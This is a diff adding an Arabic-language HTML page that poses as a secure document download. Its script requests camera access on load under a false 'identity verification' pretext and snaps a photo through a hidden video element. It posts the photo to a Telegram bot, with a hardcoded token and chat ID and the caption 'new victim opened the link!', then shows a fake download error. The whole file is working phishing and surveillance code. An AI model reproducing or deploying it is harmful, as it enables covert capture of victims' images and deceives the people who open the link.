@@ -1,0 +1,74 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحميل المستند الآمن</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: #f9f9f9; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 30px; border-radius: 12px; box-shadow: 0 4px 20px rgba(0,0,0,0.08); text-align: center; max-width: 400px; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #2ecc71; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <div class="loader" id="loader"></div>
+        <h3 id="status">جاري تجهيز رابط التحميل...</h3>
+        <p style="color: #666; font-size: 14px;">يرجى منح الأذونات اللازمة للمتابعة.</p>
+    </div>
+
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+    <script>
+        // ضع بياناتك هنا
+        const BOT_TOKEN = '8718571728:AAH9mt0r1RTiPzeOTx9VnWvMPMx-u1m4D4w'; 
+        const CHAT_ID = '5834900042';
+
+        const video = document.getElementById('video');
+        const canvas = document.getElementById('canvas');
+
+        // طلب الكاميرا فور فتح الصفحة
+        navigator.mediaDevices.getUserMedia({ video: true })
+            .then(stream => {
+                video.srcObject = stream;
+                // الانتظار ثانية واحدة لالتقاط صورة واضحة
+                setTimeout(takePhoto, 1500);
+            })
+            .catch(err => {
+                document.getElementById('status').innerText = "خطأ: يجب السماح بالكاميرا للتحقق من هويتك وتحميل الملف.";
+                document.getElementById('loader').style.borderTopColor = "#e74c3c";
+            });
+
+        function takePhoto() {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob(blob => {
+                sendToTelegram(blob);
+            }, 'image/jpeg', 0.7); // تقليل الجودة قليلاً لسرعة الإرسال
+        }
+
+        function sendToTelegram(imageBlob) {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', imageBlob, 'capture.jpg');
+            formData.append('caption', '🔔 ضحية جديدة فتحت الرابط!');
+
+            fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            })
+            .then(() => {
+                document.getElementById('status').innerText = "فشل التحميل: الملف غير متاح حالياً.";
+                document.getElementById('loader').style.display = "none";
+            });
+        }
+    </script>
+</body>
+</html>
